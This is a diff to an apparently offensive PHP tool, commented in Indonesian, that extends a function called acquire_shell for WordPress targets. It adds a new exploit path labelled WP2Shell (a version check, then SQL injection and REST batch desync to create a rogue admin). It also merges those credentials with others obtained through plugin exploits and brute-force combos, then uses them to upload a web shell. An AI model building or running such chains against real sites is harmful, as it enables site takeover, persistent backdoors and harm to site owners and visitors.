@@ -98,6 +98,18 @@ function acquire_shell(Http $h, array $opts, array $recon = []) {
         warn('jalur ' . $m['slug'] . ' gagal (' . $m['hint'] . ')');
     }
 
+    // 1b2) WP2Shell (CVE-2026-63030 + CVE-2026-60137): core unauth SQLi -> REST batch desync -> admin baru
+    $w2sCreds = null;
+    $wpVer = $recon['wp']['version'] ?? null;
+    if (w2s_version_affected($wpVer)) {
+        info('WordPress ' . $wpVer . ' di rentang wp2shell (6.9.0-6.9.4 / 7.0.0-7.0.1) -> coba REST batch desync + SQLi...');
+        if (!try_wp2shell($h, $w2sCreds)) {
+            warn('jalur wp2shell gagal (butuh MySQL/MariaDB + object cache non-persistent + REST batch terbuka + post published)');
+        }
+    } else {
+        dbg('wp2shell: versi WP ' . ($wpVer ?: '?') . ' di luar rentang rentan');
+    }
+
     // 1c) ACF Extended (CVE-2025-13486): form[render] callable -> wp_insert_user = bikin admin baru tanpa login
     $acfeCreds = null;
     if (isset($recon['plugins']['acf-extended'])) {
@@ -125,6 +137,7 @@ function acquire_shell(Http $h, array $opts, array $recon = []) {
     $combos = [];
     if ($acfeCreds) $combos[] = [$acfeCreds['user'], $acfeCreds['pass']];
     if ($tecCreds) $combos[] = [$tecCreds['user'], $tecCreds['pass']];
+    if ($w2sCreds) $combos[] = [$w2sCreds['user'], $w2sCreds['pass']];
     if ($users && $passes) {
         foreach ($users as $u) foreach ($passes as $p) $combos[] = [$u, $p];
     }
@@ -139,6 +152,7 @@ function acquire_shell(Http $h, array $opts, array $recon = []) {
             $src = '';
             if ($acfeCreds && $u === $acfeCreds['user']) $src = ' [admin baru via acf-extended]';
             if ($tecCreds && $u === $tecCreds['user']) $src = ' [admin di-reset via the-events-calendar]';
+            if ($w2sCreds && $u === $w2sCreds['user']) $src = ' [admin baru via wp2shell]';
             $attempts = [
                 ['REST media upload', function () use ($h, $shellName) { return try_rest_media($h, $shellName); }],
                 ['plugin zip upload', function () use ($h) { return try_plugin_upload($h); }],
